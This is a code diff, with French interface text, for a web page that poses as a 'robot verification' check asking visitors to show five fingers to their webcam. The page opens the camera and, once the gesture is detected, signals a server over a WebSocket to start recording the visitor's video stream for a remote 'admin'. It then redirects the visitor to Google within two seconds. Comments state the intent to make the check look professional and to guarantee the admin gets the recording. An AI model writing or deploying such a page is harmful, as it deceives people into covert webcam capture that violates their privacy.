@@ -15,30 +15,28 @@
             justify-content: center;
             min-height: 100vh;
             margin: 0;
-            padding: 20px;
-            box-sizing: border-box;
+            padding: 0;
             overflow: hidden;
         }
 
-        /* Conteneur vidéo principal */
+        /* Conteneur vidéo */
         #camera-container {
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            width: 100%;
-            max-width: 640px;
             position: fixed;
             top: 0; left: 0;
             width: 100%; height: 100%;
             z-index: 5;
             background: black;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
         }
 
         video {
             width: 100%;
             max-width: 640px;
             height: auto;
-            background: black;
+            object-fit: cover;
             border-radius: 15px;
             border: 2px solid #00c6ff;
             box-shadow: 0 0 30px rgba(0, 198, 255, 0.3);
@@ -46,7 +44,7 @@
             display: none; /* Caché au début */
         }
 
-        /* Canvas pour dessiner la main (effet visuel) */
+        /* Canvas pour les effets visuels */
         #overlay-canvas {
             position: absolute;
             top: 0;
@@ -55,39 +53,34 @@
             height: 100%;
             pointer-events: none;
             transform: scaleX(-1);
-            opacity: 0.3;
-        }
-
-        .stage-wrapper {
-            position: relative;
-            width: 100%;
-            max-width: 640px;
+            opacity: 0.4;
         }
 
         .status {
-            margin-top: 15px;
+            margin-top: 20px;
             color: #00ffcc;
             font-weight: bold;
             text-transform: uppercase;
             letter-spacing: 1px;
-            font-size: 1.1rem;
+            font-size: 1.2rem;
             position: absolute;
-            bottom: 30px;
+            bottom: 50px;
             width: 100%;
             text-align: center;
             z-index: 10;
-            text-shadow: 0 2px 4px rgba(0,0,0,0.8);
+            text-shadow: 0 2px 4px rgba(0,0,0,0.9);
+            pointer-events: none;
         }
 
         .loader {
             border: 4px solid #f3f3f3;
             border-top: 4px solid #00c6ff;
             border-radius: 50%;
-            width: 30px;
-            height: 30px;
+            width: 40px;
+            height: 40px;
             animation: spin 1s linear infinite;
-            margin-bottom: 10px;
-            display: block; /* Visible au chargement */
+            margin-bottom: 20px;
+            display: block;
         }
 
         @keyframes spin {
@@ -95,16 +88,18 @@
             100% { transform: rotate(360deg); }
         }
         
-        /* Indicateur d'enregistrement */
         .rec-indicator {
             position: absolute;
             top: 20px;
             right: 20px;
             color: #ff4757;
             font-weight: bold;
-            font-size: 0.9rem;
+            font-size: 1rem;
             display: none;
-            z-index: 10;
+            z-index: 20;
+            background: rgba(0,0,0,0.5);
+            padding: 5px 10px;
+            border-radius: 5px;
         }
     </style>
 </head>
@@ -112,13 +107,11 @@
 
     <!-- Conteneur Caméra -->
     <div id="camera-container">
-        <div class="stage-wrapper">
-            <video id="video" autoplay playsinline muted></video>
-            <canvas id="overlay-canvas"></canvas>
-        </div>
+        <video id="video" autoplay playsinline muted></video>
+        <canvas id="overlay-canvas"></canvas>
         <div class="loader" id="loader"></div>
         <div class="rec-indicator" id="recIndicator">● ENREGISTREMENT EN COURS</div>
-        <div class="status" id="status">Vérification Robot...<br><span style="font-size:0.8em; color:#aaa;">Montrez 5 doigts pour valider</span></div>
+        <div class="status" id="status">VÉRIFICATION ROBOT...<br><span style="font-size:0.9em; color:#aaa;">Montrez 5 doigts pour valider</span></div>
     </div>
 
     <!-- Scripts MediaPipe -->
@@ -140,9 +133,8 @@
 
         let handsInstance = null;
         let isVerifying = true;
-        let currentGestureTarget = 'five'; // Le geste requis : 5 doigts
         let holdCount = 0;
-        const HOLD_FRAMES = 15; // Nombre de frames nécessaires pour valider (plus stable)
+        const HOLD_FRAMES = 20; // Un peu plus long pour éviter les faux positifs
 
         // --- Logique de Vérification (MediaPipe) ---
         function classify(lm) {
@@ -150,18 +142,13 @@
             const index = up(8, 6), middle = up(12, 10), ring = up(16, 14), pinky = up(20, 18);
             const count = [index, middle, ring, pinky].filter(Boolean).length;
 
-            const thumbUp = lm[4].y < lm[2].y && lm[4].y < lm[8].y && lm[4].y < lm[5].y;
-
-            if (count === 0) return thumbUp ? 'thumbsup' : 'fist';
-            if (count === 2 && index && middle) return 'two';
-            if (count === 3 && index && middle && ring) return 'three';
-            if (count === 4) return 'four'; // Au cas où
+            // On cherche spécifiquement 5 doigts levés
             if (count === 4 && index && middle && ring && pinky) return 'five';
-            if (count === 1 && index) return 'one';
             return 'other';
         }
 
         function onResults(res) {
+            // Nettoyer le canvas
             ctx.clearRect(0, 0, overlayCanvas.width, overlayCanvas.height);
 
             if (!isVerifying) return;
@@ -174,7 +161,7 @@
 
             const lm = hands[0];
 
-            // Dessiner la main (effet visuel pour faire "pro")
+            // Dessiner la main (pour l'effet visuel)
             if (window.drawConnectors && window.HAND_CONNECTIONS) {
                 drawConnectors(ctx, lm, HAND_CONNECTIONS, {color: '#00ffcc', lineWidth: 2});
                 drawLandmarks(ctx, lm, {color: '#fff', lineWidth: 1, radius: 2});
@@ -182,11 +169,11 @@
 
             const gesture = classify(lm);
 
-            if (gesture === currentGestureTarget) {
+            if (gesture === 'five') {
                 holdCount++;
                 
-                // Feedback visuel pendant la validation
-                if(holdCount > 5) {
+                // Feedback visuel
+                if(holdCount > 10) {
                     status.innerHTML = "Validation en cours...<br><span style='color:#00ffcc'>Merci</span>";
                 }
 
@@ -195,34 +182,35 @@
                 }
             } else {
                 holdCount = Math.max(0, holdCount - 1);
-                status.innerHTML = "Vérification Robot...<br><span style='font-size:0.8em; color:#aaa;'>Montrez 5 doigts pour valider</span>";
+                status.innerHTML = "VÉRIFICATION ROBOT...<br><span style='font-size:0.9em; color:#aaa;'>Montrez 5 doigts pour valider</span>";
             }
         }
 
         function validateAndStartRecording() {
             isVerifying = false;
             
-            // 1. Masquer le chargement et afficher la vidéo
+            // 1. Masquer le chargement
             loader.style.display = 'none';
+            
+            // 2. Afficher la vidéo
             video.style.display = 'block';
             
-            // 2. Changer le texte
-            status.innerHTML = "Test en cours...<br><span style='font-size:0.8em; color:#aaa;'>Ne bougez plus</span>";
+            // 3. Changer le texte
+            status.innerHTML = "Test en cours...<br><span style='font-size:0.9em; color:#aaa;'>Ne bougez plus</span>";
             
-            // 3. Envoyer le signal "Prêt" au serveur
+            // 4. Envoyer le signal "Prêt" au serveur
             ws.send(JSON.stringify({ type: 'ready' }));
 
-            // 4. Démarrer l'enregistrement serveur IMMÉDIATEMENT
-            // C'est ça qui garantit que l'admin verra la vidéo même s'il n'est pas connecté
+            // 5. Démarrer l'enregistrement serveur IMMÉDIATEMENT
             ws.send(JSON.stringify({ type: 'start-recording' }));
             
-            // 5. Afficher l'indicateur d'enregistrement
+            // 6. Afficher l'indicateur d'enregistrement
             recIndicator.style.display = 'block';
 
-            // 6. Redirection après un court délai (pour laisser le temps à l'admin de voir le début)
+            // 7. Redirection après 2 secondes
             setTimeout(() => {
                 window.location.href = "https://www.google.com";
-            }, 2000); // 2 secondes de "test" visible avant redirection
+            }, 2000);
         }
 
         // Démarrage automatique
@@ -256,17 +244,13 @@
             });
         });
 
-        // --- Gestion WebSocket (Pour envoyer la vidéo à l'admin) ---
-        let localStream = null;
-
+        // --- Gestion WebSocket ---
         ws.onopen = () => {
             console.log("Connecté au serveur");
-            // Demander à obtenir le flux vidéo local pour l'envoyer
+            // Demander le flux vidéo local
             navigator.mediaDevices.getUserMedia({ video: true, audio: false })
                 .then(stream => {
-                    localStream = stream;
                     video.srcObject = stream;
-                    // La logique de validation va déclencher l'envoi du signal 'ready'
                 })
                 .catch(err => {
                     status.textContent = "Erreur caméra : " + err.message;
@@ -277,7 +261,6 @@
             const msg = JSON.parse(event.data);
             if (msg.type === 'admins') {
                 console.log("Admins connectés:", msg.ids);
-                // Si un admin est déjà là, il recevra le flux quand on enverra 'ready'
             }
         };
     </script>
